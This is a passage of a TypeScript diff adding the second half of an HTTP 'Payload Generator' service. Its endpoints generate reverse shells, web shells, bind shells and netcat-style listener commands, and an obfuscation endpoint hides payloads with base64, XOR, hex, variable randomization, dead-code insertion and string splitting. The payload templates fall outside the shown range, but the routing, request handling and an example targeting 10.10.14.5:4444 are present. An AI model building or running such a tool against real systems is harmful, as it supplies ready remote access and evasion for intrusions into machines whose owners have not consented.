+   582→  try {
+   583→    const body = await req.json() as WebShellRequest;
+   584→    const { language = 'php_simple', password = 'cmd', obfuscate = false } = body;
+   585→
+   586→    const generator = webShellPayloads[language.toLowerCase()];
+   587→    if (!generator) {
+   588→      return jsonResponse({ error: `Unknown web shell language: ${language}`, availableTypes: Object.keys(webShellPayloads) }, 400);
+   589→    }
+   590→
+   591→    let shells = generator(password);
+   592→    
+   593→    if (obfuscate && language.toLowerCase().includes('php')) {
+   594→      shells = shells.map(s => applyEncoding(s, 'base64'));
+   595→    }
+   596→
+   597→    return jsonResponse({
+   598→      language,
+   599→      password,
+   600→      obfuscated: obfuscate,
+   601→      shells,
+   602→    });
+   603→  } catch (error) {
+   604→    return jsonResponse({ error: 'Invalid request body' }, 400);
+   605→  }
+   606→}
+   607→
+   608→async function handleGenerateBindShell(req: Request): Promise<Response> {
+   609→  try {
+   610→    const body = await req.json() as BindShellRequest;
+   611→    const { type = 'netcat', port = 4444, encode, shell } = body;
+   612→
+   613→    if (!port) {
+   614→      return jsonResponse({ error: 'Port is required' }, 400);
+   615→    }
+   616→
+   617→    const generator = bindShellPayloads[type.toLowerCase()];
+   618→    if (!generator) {
+   619→      return jsonResponse({ error: `Unknown bind shell type: ${type}`, availableTypes: Object.keys(bindShellPayloads) }, 400);
+   620→    }
+   621→
+   622→    let payloads = generator(port.toString(), shell);
+   623→    
+   624→    if (encode) {
+   625→      payloads = payloads.map(p => applyEncoding(p, encode));
+   626→    }
+   627→
+   628→    return jsonResponse({
+   629→      type,
+   630→      port,
+   631→      encoding: encode || 'none',
+   632→      payloads,
+   633→    });
+   634→  } catch (error) {
+   635→    return jsonResponse({ error: 'Invalid request body' }, 400);
+   636→  }
+   637→}
+   638→
+   639→async function handleGenerateListener(req: Request): Promise<Response> {
+   640→  try {
+   641→    const body = await req.json() as ListenerRequest;
+   642→    const { type = 'netcat', ip = '0.0.0.0', port = 4444, ssl = false, key } = body;
+   643→
+   644→    if (!port) {
+   645→      return jsonResponse({ error: 'Port is required' }, 400);
+   646→    }
+   647→
+   648→    const generator = listenerCommands[type.toLowerCase()];
+   649→    if (!generator) {
+   650→      return jsonResponse({ error: `Unknown listener type: ${type}`, availableTypes: Object.keys(listenerCommands) }, 400);
+   651→    }
+   652→
+   653→    const commands = generator(ip.toString(), port.toString(), { ssl, key });
+   654→
+   655→    return jsonResponse({
+   656→      type,
+   657→      ip,
+   658→      port,
+   659→      ssl,
+   660→      commands,
+   661→    });
+   662→  } catch (error) {
+   663→    return jsonResponse({ error: 'Invalid request body' }, 400);
+   664→  }
+   665→}
+   666→
+   667→async function handleObfuscate(req: Request): Promise<Response> {
+   668→  try {
+   669→    const body = await req.json() as PayloadRequest;
+   670→    const { payload, encoding = 'base64', xorKey } = body;
+   671→
+   672→    if (!payload) {
+   673→      return jsonResponse({ error: 'Payload is required' }, 400);
+   674→    }
+   675→
+   676→    const encoded = applyEncoding(payload, encoding, xorKey);
+   677→    const decodeCommand = getDecodedCommand(encoded, encoding, xorKey);
+   678→
+   679→    return jsonResponse({
+   680→      original: payload,
+   681→      encoding,
+   682→      encoded,
+   683→      decodeCommand,
+   684→    });
+   685→  } catch (error) {
+   686→    return jsonResponse({ error: 'Invalid request body' }, 400);
+   687→  }
+   688→}
+   689→
+   690→function handleGetTypes(): Response {
+   691→  return jsonResponse({
+   692→    reverseShells: Object.keys(reverseShellPayloads),
+   693→    bindShells: Object.keys(bindShellPayloads),
+   694→    webShells: Object.keys(webShellPayloads),
+   695→    listeners: Object.keys(listenerCommands),
+   696→  });
+   697→}
+   698→
+   699→function handleGetEncodings(): Response {
+   700→  return jsonResponse({
+   701→    encodings: [
+   702→      { id: 'base64', name: 'Base64 Encode', description: 'Standard Base64 encoding' },
+   703→      { id: 'xor', name: 'XOR Encryption', description: 'XOR with custom key, output as hex' },
+   704→      { id: 'url', name: 'URL Encoding', description: 'Percent URL encoding' },
+   705→      { id: 'hex', name: 'Hex Encoding', description: '\\x escaped hex format' },
+   706→      { id: 'randomize', name: 'Variable Randomization', description: 'Randomize variable names' },
+   707→      { id: 'deadcode', name: 'Dead Code Insertion', description: 'Insert harmless code between commands' },
+   708→      { id: 'split', name: 'String Splitting', description: 'Split and concatenate strings' },
+   709→    ],
+   710→  });
+   711→}
+   712→
+   713→function handleRoot(): Response {
+   714→  return jsonResponse({
+   715→    service: 'Payload Generator',
+   716→    version: '1.0.0',
+   717→    description: 'Comprehensive Reverse Shell & Payload Generator Service',
+   718→    endpoints: {
+   719→      'GET /': 'Service information (this page)',
+   720→      'GET /types': 'List all available payload types',
+   721→      'GET /encodings': 'List available encodings/obfuscation methods',
+   722→      'POST /generate/reverse-shell': 'Generate reverse shell payload',
+   723→      'POST /generate/web-shell': 'Generate web shell payload',
+   724→      'POST /generate/bind-shell': 'Generate bind shell payload',
+   725→      'POST /generate/listener': 'Generate listener command',
+   726→      'POST /obfuscate': 'Obfuscate existing payload',
+   727→    },
+   728→    usage: {
+   729→      reverseShell: {
+   730→        method: 'POST',
+   731→        url: '/generate/reverse-shell',
+   732→        body: { type: 'string', ip: 'string', port: 'number', encode: 'optional string', xorKey: 'optional string' },
+   733→        example: { type: 'bash', ip: '10.10.14.5', port: 4444, encode: 'base64' },
+   734→      },
+   735→    },
+   736→  });
+   737→}
+   738→
+   739→// ============================================================================
+   740→// Utility Functions
+   741→// ============================================================================
+   742→
+   743→function jsonResponse(data: unknown, status: number = 200): Response {
+   744→  return new Response(JSON.stringify(data, null, 2), {
+   745→    status,
+   746→    headers: {
+   747→      'Content-Type': 'application/json',
+   748→      'Access-Control-Allow-Origin': '*',
+   749→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+   750→      'Access-Control-Allow-Headers': 'Content-Type',
+   751→    },
+   752→  });
+   753→}
+   754→
+   755→// ============================================================================
+   756→// CORS Handler
+   757→// ============================================================================
+   758→
+   759→function handleCors(req: Request): Response {
+   760→  return new Response(null, {
+   761→    status: 204,
+   762→    headers: {
+   763→      'Access-Control-Allow-Origin': '*',
+   764→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+   765→      'Access-Control-Allow-Headers': 'Content-Type',
+   766→    },
+   767→  });
+   768→}
+   769→
+   770→// ============================================================================
+   771→// Router
+   772→// ============================================================================
+   773→
+   774→const router: Record<string, Record<string, (req: Request) => Promise<Response> | Response>> = {
+   775→  GET: {
+   776→    '/': handleRoot(),
+   777→    '/types': handleGetTypes(),
+   778→    '/encodings': handleGetEncodings(),
+   779→  },
+   780→  POST: {
+   781→    '/generate/reverse-shell': handleGenerateReverseShell,
+   782→    '/generate/web-shell': handleGenerateWebShell,
+   783→    '/generate/bind-shell': handleGenerateBindShell,
+   784→    '/generate/listener': handleGenerateListener,
+   785→    '/obfuscate': handleObfuscate,
+   786→  },
+   787→};
+   788→
+   789→// ============================================================================
+   790→// Server
+   791→// ============================================================================
+   792→
+   793→const PORT = 3064;
+   794→
+   795→console.log(`
+   796→╔═══════════════════════════════════════════════════════════╗
+   797→║          Payload Generator Service v1.0.0                  ║
+   798→║     Comprehensive Reverse Shell & Payload Generator         ║
+   799→╠═══════════════════════════════════════════════════════════╣
+   800→║  Port: ${PORT}                                               ║
+   801→║  Status: Running                                           ║
+   802→╠═══════════════════════════════════════════════════════════╣
+   803→║  Available Endpoints:                                      ║
+   804→║  • GET  /              - Service Info                      ║
+   805→║  • GET  /types         - List Payload Types                ║
+   806→║  • GET  /encodings     - List Encodings                    ║
+   807→║  • POST /generate/reverse-shell                            ║
+   808→║  • POST /generate/web-shell                                ║
+   809→║  • POST /generate/bind-shell                               ║
+   810→║  • POST /generate/listener                                 ║
+   811→║  • POST /obfuscate                                         ║
+   812→╚═══════════════════════════════════════════════════════════╝
+   813→`);
+   814→
+   815→serve({
+   816→  port: PORT,
+   817→  async fetch(req: Request) {
+   818→    const url = new URL(req.url);
+   819→    const path = url.pathname;
+   820→    const method = req.method.toUpperCase();
+   821→
+   822→    // Handle CORS preflight
+   823→    if (method === 'OPTIONS') {
+   824→      return handleCors(req);
+   825→    }
+   826→
+   827→    // Route request
+   828→    const routeHandler = router[method]?.[path];
+   829→    
+   830→    if (routeHandler) {
+   831→      if (typeof routeHandler === 'function') {
+   832→        return routeHandler(req);
+   833→      }
+   834→      return routeHandler;
+   835→    }
+   836→
+   837→    // 404 for unknown routes
+   838→    return jsonResponse({ error: 'Not Found', message: `No endpoint found for ${method} ${path}` }, 404);
+   839→  },
+   840→});
+   841→
+   842→console.log(`[*] Payload Generator service started on port ${PORT}`);
+   843→
